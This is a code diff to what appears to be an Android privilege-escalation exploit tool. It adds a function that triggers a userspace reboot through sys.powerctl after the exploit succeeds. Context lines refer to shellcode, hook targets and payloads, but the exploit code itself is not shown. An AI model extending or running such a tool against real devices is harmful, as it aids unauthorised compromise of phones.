@@ -13,6 +13,7 @@
 #include <sys/wait.h>
 #include <sys/stat.h>
 #include <sys/utsname.h>
+#include <sys/system_properties.h>
 #include <netinet/in.h>
 #include <arpa/inet.h>
 #include "aes256.h"
@@ -376,6 +377,30 @@ static void cleanup(void) {
                    (size_t)g_libcxx_r.shell_off, 0);
 }
 
+/* Returns 1 if userspace reboot is supported by init, 0 otherwise */
+static int is_userspace_reboot_supported(void) {
+    char val[PROP_VALUE_MAX] = {0};
+    int len = __system_property_get("init.userspace_reboot.is_supported", val);
+    return (len > 0 && strcmp(val, "1") == 0);
+}
+
+/* Requests a userspace reboot via sys.powerctl */
+static int trigger_userspace_reboot(void) {
+    if (!is_userspace_reboot_supported()) {
+        printf("userspace_reboot: not supported on this device\n");
+        return -1;
+    }
+
+    int rc = __system_property_set("sys.powerctl", "reboot,userspace");
+    if (rc != 0) {
+        printf("userspace_reboot: __system_property_set failed (rc=%d)\n", rc);
+        return -1;
+    }
+
+    printf("userspace_reboot: requested via sys.powerctl\n");
+    return 0;
+}
+
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
                      size_t shellcode_size);
@@ -609,5 +634,11 @@ int fragroot_run(int encap_port, int sender_port, uint32_t spi, const char *aes_
     if (setup(argc, argv) != 0) return 2;
     int rc = exploit();
     cleanup();
+
+    if (rc == 0) {
+        usleep(200000);
+        trigger_userspace_reboot();
+    }
+
     return rc;
 }
